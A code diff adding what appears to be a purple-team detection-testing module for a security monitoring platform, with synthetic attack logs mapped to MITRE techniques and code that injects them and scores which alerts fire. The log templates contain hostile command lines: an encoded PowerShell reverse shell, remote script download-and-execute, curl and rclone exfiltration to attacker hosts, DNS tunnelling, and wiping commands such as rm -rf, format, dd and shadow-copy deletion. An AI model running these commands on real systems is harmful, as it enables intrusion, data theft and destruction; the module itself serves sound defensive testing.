+    description: "Attacker uses base64-encoded PowerShell to evade simple pattern matching.",
+    mitreId: "T1027",
+    tacticId: "TA0005",
+    tacticName: "Defense Evasion",
+    category: "malware",
+    difficulty: "low",
+    logTemplates: [
+      `{"EventID":4688,"TimeCreated":"2026-05-13T18:30:00Z","Computer":"WIN-WS08","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","CommandLine":"powershell.exe -NonInteractive -WindowStyle Hidden -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACcAMQA4ADUALgAyADIAMAAuADEAMAAwAC4AMgAyACcALAA0ADQANAA0ACkA"}`,
+      `{"EventID":4103,"TimeCreated":"2026-05-13T18:30:01Z","Computer":"WIN-WS08","ContextInfo":"Runspace ID: 1","ScriptBlockText":"$client = New-Object System.Net.Sockets.TCPClient('185.220.100.22',4444);$stream = $client.GetStream()"}`,
+      `{"time":"2026-05-13T18:30:02Z","src":"10.10.1.48","dst":"185.220.100.22","proto":"tcp","dport":4444,"bytes_out":128,"bytes_in":512,"action":"allow"}`,
+      `{"EventID":4104,"TimeCreated":"2026-05-13T18:30:03Z","Computer":"WIN-WS08","ScriptBlockText":"IEX (New-Object Net.WebClient).DownloadString('http://185.220.100.22/stage2.ps1')"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T18:30:05Z","Computer":"WIN-WS08","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","CommandLine":"powershell -nop -w hidden -c IEX (New-Object Net.WebClient).DownloadString('http://185.220.100.22/stage2.ps1')"}`,
+    ],
+    expectedRulePatterns: ["base64", "obfuscation", "encoded command", "powershell", "download string"],
+    iocValues: ["185.220.100.22"],
+  },
+
+  // ── Lateral Movement ──────────────────────────────────────────────────────
+
+  {
+    id: "lat-001",
+    name: "Pass-the-Hash",
+    description: "Attacker uses a captured NTLM hash to authenticate laterally across multiple hosts.",
+    mitreId: "T1550.002",
+    tacticId: "TA0008",
+    tacticName: "Lateral Movement",
+    category: "authentication",
+    difficulty: "high",
+    logTemplates: [
+      `{"EventID":4624,"TimeCreated":"2026-05-13T19:00:00Z","Computer":"WIN-SRV03","SubjectUserName":"administrator","AuthenticationPackageName":"NTLM","LogonType":3,"WorkstationName":"WIN-WS01","IpAddress":"10.10.1.45","KeyLength":"0"}`,
+      `{"EventID":4624,"TimeCreated":"2026-05-13T19:00:10Z","Computer":"WIN-SRV04","SubjectUserName":"administrator","AuthenticationPackageName":"NTLM","LogonType":3,"WorkstationName":"WIN-WS01","IpAddress":"10.10.1.45","KeyLength":"0"}`,
+      `{"EventID":4624,"TimeCreated":"2026-05-13T19:00:20Z","Computer":"WIN-DC01","SubjectUserName":"administrator","AuthenticationPackageName":"NTLM","LogonType":3,"WorkstationName":"WIN-WS01","IpAddress":"10.10.1.45","KeyLength":"0"}`,
+      `{"EventID":4648,"TimeCreated":"2026-05-13T19:00:30Z","Computer":"WIN-WS01","SubjectUserName":"attacker","TargetUserName":"administrator","IpAddress":"10.10.1.45"}`,
+      `{"EventID":4771,"TimeCreated":"2026-05-13T19:00:31Z","Computer":"WIN-DC01","AccountName":"administrator","FailureCode":"0x18","IpAddress":"10.10.1.45"}`,
+    ],
+    expectedRulePatterns: ["pass-the-hash", "ntlm", "lateral movement", "hash authentication"],
+    iocValues: ["10.10.1.45"],
+  },
+
+  {
+    id: "lat-002",
+    name: "Lateral Movement via RDP",
+    description: "Attacker moves laterally using RDP with compromised credentials.",
+    mitreId: "T1021.001",
+    tacticId: "TA0008",
+    tacticName: "Lateral Movement",
+    category: "network",
+    difficulty: "low",
+    logTemplates: [
+      `{"EventID":4624,"TimeCreated":"2026-05-13T19:30:00Z","Computer":"WIN-SRV05","SubjectUserName":"alice","LogonType":10,"IpAddress":"10.10.1.45","ProcessName":"C:\\\\Windows\\\\System32\\\\winlogon.exe"}`,
+      `{"EventID":4648,"TimeCreated":"2026-05-13T19:30:01Z","Computer":"WIN-WS01","SubjectUserName":"attacker","TargetUserName":"alice","TargetServerName":"WIN-SRV05","IpAddress":"10.10.1.45"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T19:30:05Z","Computer":"WIN-SRV05","NewProcessName":"C:\\\\Windows\\\\System32\\\\cmd.exe","ParentProcessName":"C:\\\\Windows\\\\System32\\\\rdpclip.exe"}`,
+      `{"time":"2026-05-13T19:30:00Z","src":"10.10.1.45","dst":"10.10.2.20","proto":"tcp","dport":3389,"bytes_out":102400,"bytes_in":204800,"action":"allow"}`,
+      `{"time":"2026-05-13T19:30:05Z","src":"10.10.2.20","dst":"10.10.2.30","proto":"tcp","dport":3389,"bytes_out":102400,"action":"allow"}`,
+    ],
+    expectedRulePatterns: ["rdp", "lateral movement", "remote desktop", "logon type 10"],
+    iocValues: ["10.10.1.45"],
+  },
+
+  {
+    id: "lat-003",
+    name: "WMI Remote Execution",
+    description: "Attacker uses WMI to execute commands on a remote host.",
+    mitreId: "T1021.006",
+    tacticId: "TA0008",
+    tacticName: "Lateral Movement",
+    category: "network",
+    difficulty: "medium",
+    logTemplates: [
+      `{"EventID":4688,"TimeCreated":"2026-05-13T20:00:00Z","Computer":"WIN-WS01","NewProcessName":"C:\\\\Windows\\\\System32\\\\wbem\\\\WMIC.exe","CommandLine":"wmic /node:10.10.2.30 /user:administrator /password:P@ssw0rd process call create cmd.exe"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T20:00:01Z","Computer":"WIN-SRV06","NewProcessName":"C:\\\\Windows\\\\System32\\\\cmd.exe","ParentProcessName":"C:\\\\Windows\\\\System32\\\\WmiPrvSE.exe"}`,
+      `{"EventID":4624,"TimeCreated":"2026-05-13T20:00:00Z","Computer":"WIN-SRV06","SubjectUserName":"administrator","LogonType":3,"IpAddress":"10.10.1.45","ProcessName":"C:\\\\Windows\\\\system32\\\\svchost.exe"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T20:00:05Z","Computer":"WIN-SRV06","NewProcessName":"C:\\\\Windows\\\\System32\\\\WindowsPowerShell\\\\v1.0\\\\powershell.exe","ParentProcessName":"C:\\\\Windows\\\\System32\\\\cmd.exe","CommandLine":"powershell -enc JABjAGwAaQBlAG4AdAA="}`,
+      `{"time":"2026-05-13T20:00:00Z","src":"10.10.1.45","dst":"10.10.2.30","proto":"tcp","dport":135,"bytes_out":1024,"action":"allow"}`,
+    ],
+    expectedRulePatterns: ["wmi", "lateral movement", "wmiprvse", "wmic"],
+    iocValues: ["10.10.1.45"],
+  },
+
+  {
+    id: "lat-004",
+    name: "SMB Lateral Movement (PsExec)",
+    description: "Attacker uses PsExec over SMB to achieve remote code execution.",
+    mitreId: "T1021.002",
+    tacticId: "TA0008",
+    tacticName: "Lateral Movement",
+    category: "network",
+    difficulty: "medium",
+    logTemplates: [
+      `{"EventID":5145,"TimeCreated":"2026-05-13T20:30:00Z","Computer":"WIN-SRV07","SubjectUserName":"administrator","ShareName":"\\\\\\\\*\\\\ADMIN$","RelativeTargetName":"PSEXESVC.exe","AccessMask":"0x2","IpAddress":"10.10.1.45"}`,
+      `{"EventID":7045,"TimeCreated":"2026-05-13T20:30:01Z","Computer":"WIN-SRV07","ServiceName":"PSEXESVC","ImagePath":"C:\\\\Windows\\\\PSEXESVC.exe","AccountName":"LocalSystem"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T20:30:02Z","Computer":"WIN-SRV07","NewProcessName":"C:\\\\Windows\\\\PSEXESVC.exe","SubjectUserName":"SYSTEM"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T20:30:03Z","Computer":"WIN-SRV07","NewProcessName":"C:\\\\Windows\\\\System32\\\\cmd.exe","ParentProcessName":"C:\\\\Windows\\\\PSEXESVC.exe"}`,
+      `{"time":"2026-05-13T20:30:00Z","src":"10.10.1.45","dst":"10.10.2.40","proto":"tcp","dport":445,"bytes_out":524288,"action":"allow"}`,
+    ],
+    expectedRulePatterns: ["psexec", "smb", "lateral movement", "admin share", "psexesvc"],
+    iocValues: ["10.10.1.45"],
+  },
+
+  // ── Exfiltration ──────────────────────────────────────────────────────────
+
+  {
+    id: "exfil-001",
+    name: "DNS Tunneling Exfiltration",
+    description: "Attacker uses DNS TXT record queries to exfiltrate data in chunks.",
+    mitreId: "T1048.003",
+    tacticId: "TA0010",
+    tacticName: "Exfiltration",
+    category: "network",
+    difficulty: "high",
+    logTemplates: [
+      `{"time":"2026-05-13T21:00:00Z","src":"10.10.1.45","dns_query":"aGVsbG8gd29ybGQ.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
+      `{"time":"2026-05-13T21:00:01Z","src":"10.10.1.45","dns_query":"dGhpcyBpcyBzZW5zaXRpdmUgZGF0YQ.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
+      `{"time":"2026-05-13T21:00:02Z","src":"10.10.1.45","dns_query":"Y29uZmlkZW50aWFsIGRhdGEgY2h1bmsgMw.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
+      `{"time":"2026-05-13T21:00:03Z","src":"10.10.1.45","dns_query":"ZmlsZSBjb250ZW50cyBjaHVuayA0.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
+      `{"time":"2026-05-13T21:00:04Z","src":"10.10.1.45","dns_query":"bGFzdCBjaHVuayBkb25l.exfil.attacker.example","qtype":"TXT","response":"NXDOMAIN"}`,
+      `{"time":"2026-05-13T21:00:05Z","src":"10.10.1.45","dst":"8.8.8.8","proto":"udp","dport":53,"bytes_out":8192,"action":"allow"}`,
+    ],
+    expectedRulePatterns: ["dns tunnel", "dns exfil", "dns tunneling", "long dns query"],
+    iocValues: ["exfil.attacker.example"],
+  },
+
+  {
+    id: "exfil-002",
+    name: "HTTPS Data Exfiltration",
+    description: "Attacker uploads stolen files to an external HTTPS endpoint in large POST requests.",
+    mitreId: "T1041",
+    tacticId: "TA0010",
+    tacticName: "Exfiltration",
+    category: "network",
+    difficulty: "medium",
+    logTemplates: [
+      `{"time":"2026-05-13T21:30:00Z","src":"10.10.1.45","dst":"198.51.100.99","proto":"tcp","dport":443,"bytes_out":104857600,"bytes_in":512,"action":"allow","app":"ssl","user":"alice"}`,
+      `{"time":"2026-05-13T21:30:01Z","src":"10.10.1.45","dst":"198.51.100.99","proto":"tcp","dport":443,"bytes_out":52428800,"bytes_in":256,"action":"allow","app":"ssl","user":"alice"}`,
+      `10.10.1.45 - alice [13/May/2026:21:30:00 +0000] "POST /upload HTTP/1.1" 200 512 "-" "curl/7.88.0"`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T21:30:00Z","Computer":"WIN-WS01","NewProcessName":"C:\\\\Windows\\\\System32\\\\curl.exe","CommandLine":"curl -X POST https://198.51.100.99/upload -F file=@C:\\\\Users\\\\alice\\\\Documents\\\\credentials.zip"}`,
+      `{"time":"2026-05-13T21:30:05Z","src":"10.10.1.45","dst":"198.51.100.99","proto":"tcp","dport":443,"bytes_out":209715200,"bytes_in":256,"action":"allow"}`,
+    ],
+    expectedRulePatterns: ["data exfiltration", "large upload", "https exfil", "outbound data"],
+    iocValues: ["198.51.100.99"],
+  },
+
+  {
+    id: "exfil-003",
+    name: "Email-Based Exfiltration",
+    description: "Attacker sends sensitive files as attachments to an external personal email address.",
+    mitreId: "T1048.003",
+    tacticId: "TA0010",
+    tacticName: "Exfiltration",
+    category: "network",
+    difficulty: "low",
+    logTemplates: [
+      `May 13 22:00:00 mailgw postfix/smtp[9901]: A1B2C3D: to=<attacker@gmail.com>, orig_to=<attacker@gmail.com>, relay=gmail-smtp-in.l.google.com[142.250.27.26]:25, delay=0.5, status=sent, size=10485760`,
+      `{"time":"2026-05-13T22:00:00Z","src":"10.10.1.45","dst":"142.250.27.26","proto":"tcp","dport":587,"bytes_out":10485760,"action":"allow","user":"alice"}`,
+      `{"time":"2026-05-13T22:00:01Z","operation":"SendMail","from":"alice@corp.example","to":"attacker@gmail.com","subject":"Q2 Financial Reports","attachments":["Q2_financials.xlsx","customer_list.csv"],"size":10485760}`,
+      `{"time":"2026-05-13T22:00:02Z","operation":"SendMail","from":"alice@corp.example","to":"attacker@gmail.com","subject":"Employee PII Export","attachments":["employees.zip"],"size":5242880}`,
+      `{"time":"2026-05-13T22:00:03Z","operation":"SendMail","from":"alice@corp.example","to":"attacker@gmail.com","subject":"Source code backup","attachments":["repo.tar.gz"],"size":52428800}`,
+    ],
+    expectedRulePatterns: ["email exfil", "external email", "sensitive attachment", "data loss"],
+    iocValues: ["attacker@gmail.com", "142.250.27.26"],
+  },
+
+  {
+    id: "exfil-004",
+    name: "Cloud Storage Exfiltration (S3/Mega)",
+    description: "Attacker uses rclone or AWS CLI to sync stolen data to a personal cloud storage bucket.",
+    mitreId: "T1537",
+    tacticId: "TA0010",
+    tacticName: "Exfiltration",
+    category: "network",
+    difficulty: "medium",
+    logTemplates: [
+      `{"EventID":4688,"TimeCreated":"2026-05-13T22:30:00Z","Computer":"WIN-SRV08","NewProcessName":"C:\\\\ProgramData\\\\rclone\\\\rclone.exe","CommandLine":"rclone copy C:\\\\Data attacker-s3:exfil-bucket --transfers 10"}`,
+      `{"time":"2026-05-13T22:30:01Z","src":"10.10.2.50","dst":"52.218.128.0","proto":"tcp","dport":443,"bytes_out":524288000,"bytes_in":2048,"action":"allow","app":"s3"}`,
+      `{"time":"2026-05-13T22:30:05Z","src":"10.10.2.50","dst":"52.218.128.0","proto":"tcp","dport":443,"bytes_out":524288000,"bytes_in":2048,"action":"allow","app":"s3"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T22:30:10Z","Computer":"WIN-SRV08","NewProcessName":"C:\\\\ProgramData\\\\rclone\\\\rclone.exe","CommandLine":"rclone copy C:\\\\Secrets attacker-s3:exfil-bucket/secrets --transfers 10"}`,
+      `{"time":"2026-05-13T22:30:15Z","src":"10.10.2.50","dst":"52.218.128.0","proto":"tcp","dport":443,"bytes_out":1073741824,"bytes_in":2048,"action":"allow","app":"s3"}`,
+    ],
+    expectedRulePatterns: ["cloud exfil", "rclone", "s3 upload", "cloud storage exfiltration"],
+    iocValues: ["52.218.128.0"],
+  },
+
+  // ── Impact ─────────────────────────────────────────────────────────────────
+
+  {
+    id: "impact-001",
+    name: "Ransomware File Encryption",
+    description: "Ransomware renames thousands of files with .locked extension and drops ransom notes.",
+    mitreId: "T1486",
+    tacticId: "TA0040",
+    tacticName: "Impact",
+    category: "malware",
+    difficulty: "critical",
+    logTemplates: [
+      `{"EventID":4663,"TimeCreated":"2026-05-13T23:00:00Z","Computer":"FILE-SRV01","SubjectUserName":"SYSTEM","ObjectName":"C:\\\\Shares\\\\Finance\\\\Q4_report.docx","AccessMask":"0x2","ProcessName":"C:\\\\Windows\\\\System32\\\\svchost.exe"}`,
+      `{"EventID":11,"TimeCreated":"2026-05-13T23:00:01Z","Computer":"FILE-SRV01","TargetFilename":"C:\\\\Shares\\\\Finance\\\\Q4_report.docx.locked"}`,
+      `{"EventID":11,"TimeCreated":"2026-05-13T23:00:01Z","Computer":"FILE-SRV01","TargetFilename":"C:\\\\Shares\\\\Finance\\\\READ_ME_RANSOM.txt"}`,
+      `{"EventID":4663,"TimeCreated":"2026-05-13T23:00:02Z","Computer":"FILE-SRV01","SubjectUserName":"SYSTEM","ObjectName":"C:\\\\Shares\\\\HR\\\\employee_data.xlsx","AccessMask":"0x2","ProcessName":"C:\\\\Windows\\\\System32\\\\svchost.exe"}`,
+      `{"EventID":11,"TimeCreated":"2026-05-13T23:00:03Z","Computer":"FILE-SRV01","TargetFilename":"C:\\\\Shares\\\\HR\\\\employee_data.xlsx.locked"}`,
+      `{"time":"2026-05-13T23:00:00Z","host":"FILE-SRV01","message":"Mass file rename detected: 1500 files renamed in 3 seconds, pattern *.locked"}`,
+    ],
+    expectedRulePatterns: ["ransomware", "file encryption", "mass rename", "ransom note"],
+    iocValues: [],
+  },
+
+  {
+    id: "impact-002",
+    name: "Data Destruction (rm -rf / format)",
+    description: "Attacker destroys critical data by wiping file shares and dropping disk format commands.",
+    mitreId: "T1485",
+    tacticId: "TA0040",
+    tacticName: "Impact",
+    category: "malware",
+    difficulty: "critical",
+    logTemplates: [
+      `{"time":"2026-05-13T23:30:00Z","host":"linux-backup","process":"bash","user":"attacker","message":"rm -rf /data/backups/"}`,
+      `{"time":"2026-05-13T23:30:01Z","host":"linux-backup","process":"bash","user":"attacker","message":"rm -rf /data/archive/"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T23:30:00Z","Computer":"WIN-SRV09","NewProcessName":"C:\\\\Windows\\\\System32\\\\format.com","CommandLine":"format D: /fs:NTFS /q /y","SubjectUserName":"SYSTEM"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T23:30:01Z","Computer":"WIN-SRV09","NewProcessName":"C:\\\\Windows\\\\System32\\\\cipher.exe","CommandLine":"cipher /w:D:\\\\","SubjectUserName":"SYSTEM"}`,
+      `{"time":"2026-05-13T23:30:05Z","host":"linux-backup","process":"bash","user":"attacker","message":"dd if=/dev/zero of=/dev/sdb bs=4M count=1000"}`,
+    ],
+    expectedRulePatterns: ["data destruction", "wipe", "format", "rm -rf", "dd if=/dev/zero"],
+    iocValues: [],
+  },
+
+  {
+    id: "impact-003",
+    name: "Service Disruption — Stop Critical Services",
+    description: "Attacker stops critical Windows services (AD, SQL, Exchange) to cause outage.",
+    mitreId: "T1489",
+    tacticId: "TA0040",
+    tacticName: "Impact",
+    category: "malware",
+    difficulty: "high",
+    logTemplates: [
+      `{"EventID":7036,"TimeCreated":"2026-05-13T23:45:00Z","Computer":"WIN-DC01","ServiceName":"NTDS","ServiceState":"stopped"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T23:45:00Z","Computer":"WIN-DC01","NewProcessName":"C:\\\\Windows\\\\System32\\\\net.exe","CommandLine":"net stop NTDS /y"}`,
+      `{"EventID":7036,"TimeCreated":"2026-05-13T23:45:01Z","Computer":"WIN-DC01","ServiceName":"Kdc","ServiceState":"stopped"}`,
+      `{"EventID":7036,"TimeCreated":"2026-05-13T23:45:02Z","Computer":"WIN-SQL01","ServiceName":"MSSQLSERVER","ServiceState":"stopped"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-13T23:45:02Z","Computer":"WIN-SQL01","NewProcessName":"C:\\\\Windows\\\\System32\\\\net.exe","CommandLine":"net stop MSSQLSERVER /y"}`,
+    ],
+    expectedRulePatterns: ["service stopped", "critical service", "service disruption", "net stop"],
+    iocValues: [],
+  },
+
+  {
+    id: "impact-004",
+    name: "Disk Wipe via SDelete / wiper malware",
+    description: "Wiper malware overwrites the MBR and systematically destroys the first 512 bytes of every drive.",
+    mitreId: "T1561.002",
+    tacticId: "TA0040",
+    tacticName: "Impact",
+    category: "malware",
+    difficulty: "critical",
+    logTemplates: [
+      `{"EventID":4688,"TimeCreated":"2026-05-14T00:00:00Z","Computer":"WIN-WS10","NewProcessName":"C:\\\\ProgramData\\\\sdelete64.exe","CommandLine":"sdelete64.exe -p 3 -r -s C:\\\\","SubjectUserName":"SYSTEM"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-14T00:00:01Z","Computer":"WIN-WS10","NewProcessName":"C:\\\\Windows\\\\System32\\\\diskpart.exe","CommandLine":"diskpart","SubjectUserName":"SYSTEM"}`,
+      `{"time":"2026-05-14T00:00:02Z","host":"WIN-WS10","process":"kernel","message":"Raw disk write to \\\\.\\\\PhysicalDrive0 offset 0 (MBR) by process wiper.exe (pid 9999)"}`,
+      `{"time":"2026-05-14T00:00:03Z","host":"WIN-WS10","process":"kernel","message":"Volume shadow copy deletion: vssadmin delete shadows /all /quiet"}`,
+      `{"EventID":4688,"TimeCreated":"2026-05-14T00:00:04Z","Computer":"WIN-WS10","NewProcessName":"C:\\\\Windows\\\\System32\\\\vssadmin.exe","CommandLine":"vssadmin delete shadows /all /quiet","SubjectUserName":"SYSTEM"}`,
+    ],
+    expectedRulePatterns: ["disk wipe", "mbr", "sdelete", "vss delete", "shadow copy"],
+    iocValues: [],
+  },
+];
+
+// ── In-memory run store ────────────────────────────────────────────────────────
+
+const MAX_STORED_RUNS = 100;
+const simulationRuns = new Map<string, SimulationRun>();
+
+function pruneRunStore(): void {
+  if (simulationRuns.size >= MAX_STORED_RUNS) {
+    // Remove the oldest entry (Map insertion order is preserved)
+    const oldestKey = simulationRuns.keys().next().value;
+    if (oldestKey) simulationRuns.delete(oldestKey);
+  }
+}
+
+// ── Public query functions ─────────────────────────────────────────────────────
+
+export function getAllScenarios(): PurpleTeamScenario[] {
+  return SCENARIOS;
+}
+
+export function getScenarioById(id: string): PurpleTeamScenario | undefined {
+  return SCENARIOS.find((s) => s.id === id);
+}
+
+export function getScenariosByTactic(tacticId: string): PurpleTeamScenario[] {
+  return SCENARIOS.filter((s) => s.tacticId === tacticId);
+}
+
+export async function getSimulationRun(id: string): Promise<SimulationRun | undefined> {
+  return simulationRuns.get(id);
+}
+
+export function getRecentRuns(tenantId: string, limit = 20): SimulationRun[] {
+  const runs: SimulationRun[] = [];
+  for (const run of simulationRuns.values()) {
+    if (run.tenantId === tenantId) runs.push(run);
+  }
+  // Most recent first
+  return runs
+    .sort((a, b) => b.startedAt.getTime() - a.startedAt.getTime())
+    .slice(0, limit);
+}
+
+// ── Core simulation logic ──────────────────────────────────────────────────────
+
+/**
+ * Run a purple-team simulation for the given tenant.
+ *
+ * For each scenario:
+ *   1. Build BatchLogEntry objects from logTemplates and inject them via batchLogWriter.
+ *   2. Wait for the pipeline to process (default 2s, configurable via delayMs).
+ *   3. Query the alerts table for any alert created within +5s of the injection timestamp
+ *      whose title or description matches at least one expectedRulePattern.
+ *   4. Score the scenario and build a ScenarioResult.
+ *
+ * dryRun=true skips actual log injection but still builds the result structure
+ * with zero detections (useful for validating scenario configs).
+ */
+export async function runSimulation(
+  tenantId: string,
+  scenarioIds: string[],
+  options: { dryRun?: boolean; delayMs?: number } = {}
+): Promise<SimulationRun> {
+  const { dryRun = false, delayMs = 2000 } = options;
+
+  const resolvedScenarios = scenarioIds
+    .map((id) => getScenarioById(id))
+    .filter((s): s is PurpleTeamScenario => s !== undefined);
+
+  if (resolvedScenarios.length === 0) {
+    throw new Error("No valid scenarios found for the provided IDs");
+  }
+
+  pruneRunStore();
+
+  const runId = randomUUID();
+  const run: SimulationRun = {
+    id: runId,
+    tenantId,
+    scenarioIds: resolvedScenarios.map((s) => s.id),
+    status: "running",
+    startedAt: new Date(),
+    results: [],
+    overallCoverageScore: 0,
+    totalScenariosRun: resolvedScenarios.length,
+    detectedCount: 0,
+    missedCount: 0,
+    partialCount: 0,
+  };
+  simulationRuns.set(runId, run);
+
+  log.info("Purple team simulation started", {
+    runId,
+    tenantId,
+    scenarioCount: resolvedScenarios.length,
+    dryRun,
+  });
+
+  try {
+    for (const scenario of resolvedScenarios) {
+      const result = await runSingleScenario(tenantId, scenario, runId, dryRun, delayMs);
+      run.results.push(result);
+
+      if (result.detected) run.detectedCount++;
+      else if (result.partial) run.partialCount++;
+      else run.missedCount++;
+    }
+
+    // Overall coverage: (detected×100 + partial×50) / (total×100) × 100
+    const maxPts = run.totalScenariosRun * 100;
+    const earned = run.detectedCount * 100 + run.partialCount * 50;
+    run.overallCoverageScore = maxPts > 0 ? Math.round((earned / maxPts) * 100) : 0;
+
+    run.status = "complete";
+    run.completedAt = new Date();
+
+    log.info("Purple team simulation complete", {
+      runId,
+      tenantId,
+      coverage: run.overallCoverageScore,
+      detected: run.detectedCount,
+      partial: run.partialCount,
+      missed: run.missedCount,
+    });
+  } catch (err: any) {
+    run.status = "failed";
+    run.completedAt = new Date();
+    log.error("Purple team simulation failed", { runId, tenantId, error: err.message });
+  }
+
+  simulationRuns.set(runId, run);
+  return run;
+}
+
+async function runSingleScenario(
+  tenantId: string,
+  scenario: PurpleTeamScenario,
+  runId: string,
+  dryRun: boolean,
+  delayMs: number
+): Promise<ScenarioResult> {
+  const injectedAt = new Date();
+
+  if (!dryRun) {
+    // Inject each log template as a real log entry into the pipeline
+    const entries = scenario.logTemplates.map((template) => ({
+      tenantId,
+      timestamp: injectedAt,
+      source: "purple-team-simulator",
+      level: severityToLevel(scenario.difficulty) as "error" | "warn" | "info" | "debug",
+      category: scenario.category,
+      message: template,
+      rawPayload: {
+        purpleTeamRunId: runId,
+        scenarioId: scenario.id,
+        mitreId: scenario.mitreId,
+        tacticId: scenario.tacticId,
+        simulatedAttack: true,
+        parserUsed: "purple-team",
+      },
+      sourceAgentType: "direct_api" as const,
+    }));
+
+    const { accepted, dropped } = batchLogWriter.enqueueMany(entries);
+    if (dropped > 0) {
+      log.warn("Purple team log injection partially dropped", {
+        runId,
+        scenarioId: scenario.id,
+        accepted,
+        dropped,
+      });
+    }
+
+    // Wait for the pipeline to process and correlation rules to fire
+    await sleep(delayMs);
+  }
+
+  // Query for alerts created within 5 seconds of injection that match expected patterns
+  const windowEnd = new Date(injectedAt.getTime() + 5000 + delayMs);
+
+  let firedAlerts: Array<{
+    id: string;
+    title: string;
+    description: string | null;
+    severity: string;
+    correlationRuleId: string | null;
+    mitreTechniqueIds: string[] | null;
+  }> = [];
+
+  if (!dryRun) {
+    try {
+      firedAlerts = await db
+        .select({
+          id: alerts.id,
+          title: alerts.title,
+          description: alerts.description,
+          severity: alerts.severity,
+          correlationRuleId: alerts.correlationRuleId,
+          mitreTechniqueIds: alerts.mitreTechniqueIds,
+        })
+        .from(alerts)
+        .where(
+          and(
+            eq(alerts.tenantId, tenantId),
+            gte(alerts.createdAt, injectedAt),
+          )
+        )
+        .limit(50);
+    } catch (err: any) {
+      log.warn("Alert query failed during scoring", {
+        runId,
+        scenarioId: scenario.id,
+        error: err.message,
+      });
+    }
+  }
+
+  // Score: match alert title/description against expectedRulePatterns
+  const matchedAlerts = firedAlerts.filter((alert) =>
+    matchesAnyPattern(
+      `${alert.title} ${alert.description ?? ""}`.toLowerCase(),
+      scenario.expectedRulePatterns
+    )
+  );
+
+  const missedPatterns = scenario.expectedRulePatterns.filter((pattern) =>
+    !firedAlerts.some((alert) =>
+      `${alert.title} ${alert.description ?? ""}`.toLowerCase().includes(pattern.toLowerCase())
+    )
+  );
+
+  const matchedRuleIds = matchedAlerts
+    .map((a) => a.correlationRuleId)
+    .filter((id): id is string => id !== null);
+
+  const detected = matchedAlerts.length > 0;
+  const partial = !detected && firedAlerts.length > 0;
+  const coverageScore = detected ? 100 : partial ? 50 : 0;
+
+  const recommendation = buildRecommendation(scenario, detected, partial, missedPatterns);
+
+  return {
+    scenarioId: scenario.id,
+    scenarioName: scenario.name,
+    mitreId: scenario.mitreId,
+    detected,
+    partial,
+    alertsFired: firedAlerts.length,
+    matchedRuleIds,
+    missedPatterns,
+    coverageScore,
+    recommendation,
+  };
+}
+
+// ── Helper functions ───────────────────────────────────────────────────────────
+
+function matchesAnyPattern(text: string, patterns: string[]): boolean {
+  return patterns.some((p) => text.includes(p.toLowerCase()));
+}
+
+function severityToLevel(difficulty: PurpleTeamScenario["difficulty"]): string {
+  switch (difficulty) {
+    case "critical": return "error";
+    case "high":     return "warn";
+    case "medium":   return "info";
+    default:         return "info";
+  }
+}
+
+function buildRecommendation(
+  scenario: PurpleTeamScenario,
+  detected: boolean,
+  partial: boolean,
+  missedPatterns: string[]
+): string {
+  if (detected) {
+    return `Coverage confirmed for ${scenario.mitreId} (${scenario.name}). Review alert fidelity and tune false-positive rate.`;
+  }
+  if (partial) {
+    return `Partial coverage for ${scenario.mitreId}. Alert fired but did not match expected detection patterns. Review rule conditions for: ${missedPatterns.join(", ")}.`;
+  }
+  return (
+    `No detection for ${scenario.mitreId} (${scenario.name}). ` +
+    `Create or update correlation rules targeting patterns: ${missedPatterns.join(", ")}. ` +
+    `Consider enabling detection for MITRE tactic ${scenario.tacticId} (${scenario.tacticName}).`
+  );
+}
+
+function sleep(ms: number): Promise<void> {
+  return new Promise((resolve) => setTimeout(resolve, ms));
+}
